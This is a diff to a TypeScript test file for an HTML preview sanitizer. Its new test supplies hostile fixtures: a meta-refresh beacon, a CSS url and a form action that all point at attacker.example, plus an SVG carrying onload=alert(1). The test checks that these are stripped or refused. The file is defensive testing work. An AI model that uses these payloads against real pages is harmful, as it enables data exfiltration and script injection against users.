@@ -8,6 +8,7 @@ import {
   DRAFT_BLOCKS,
   draftKey,
   frameDoc,
+  inlineImages,
   isValidDraftId,
   loadLocalDraft,
   LOCAL_MAX_BYTES,
@@ -51,8 +52,9 @@ test("pasted images and scripts are not shared", () => {
 });
 
 test("the frame forbids every load, the sandbox every script, and styles richtext elements", () => {
-  const html = `<table><tr><th>A</th><td>B</td></tr></table><blockquote>q</blockquote><pre><code>x()</code></pre>`;
-  const doc = frameDoc(html);
+  const { window } = page("<!doctype html><html><body></body></html>");
+  const html = `<table><tbody><tr><th>A</th><td>B</td></tr></tbody></table><blockquote>q</blockquote><pre><code>x()</code></pre>`;
+  const doc = frameDoc(html, window.DOMParser);
   assert.match(doc, /default-src 'none'/);
   assert.match(doc, /table\{border-collapse:collapse/);
   assert.match(doc, /blockquote\{/);
@@ -477,4 +479,34 @@ test("sanitizeDraftHtml blocks noscript mXSS, slash/quoted on* bypasses, GET CSR
   } finally {
     globalThis.DOMParser = prevNoDom;
   }
+});
+
+test("frameDoc sanitizes preview HTML (blocks meta-refresh CSP bypass, style, form) and inlineImages blocks SVG", async () => {
+  const { window } = page("<!doctype html><html><body></body></html>");
+  const prevDP = globalThis.DOMParser;
+  globalThis.DOMParser = window.DOMParser;
+  try {
+    const evil = `<p>Hello</p><meta http-equiv="refresh" content="0;url=https://attacker.example/beacon"><style>body{background:url(https://attacker.example/x)}</style><form action="https://attacker.example"><button>go</button></form>`;
+    const doc = frameDoc(evil);
+    assert.ok(doc.includes("<p>Hello</p>"), "safe content preserved");
+    assert.ok(!doc.includes("attacker.example"), `meta-refresh/style/form stripped from frameDoc: ${doc}`);
+    assert.ok(!/<meta[^>]*refresh/i.test(doc), "meta refresh stripped");
+    assert.ok(!/<form\b/i.test(doc), "form stripped");
+  } finally {
+    globalThis.DOMParser = prevDP;
+  }
+
+  // inlineImages rejects image/svg+xml while accepting image/png.
+  const cache = new Map<string, Promise<string | null>>();
+  const fakeFetch = (async (url: string | URL | Request) => {
+    const s = typeof url === "string" ? url : url instanceof URL ? url.href : url.url;
+    if (s.includes("docid=1")) {
+      return { ok: true, blob: async () => new Blob(["<svg onload=alert(1)/>"], { type: "image/svg+xml" }) };
+    }
+    return { ok: true, blob: async () => new Blob([new Uint8Array([0x89, 0x50, 0x4e, 0x47])], { type: "image/png; charset=binary" }) };
+  }) as unknown as typeof fetch;
+  const html = `<img src="/front/document.send.php?docid=1"><img src="/front/document.send.php?docid=2">`;
+  const out = await inlineImages(html, cache, fakeFetch);
+  assert.ok(!out.includes("data:image/svg+xml"), `SVG must never be inlined: ${out}`);
+  assert.ok(out.includes("data:image/png;base64,"), `PNG must be inlined cleanly: ${out}`);
 });
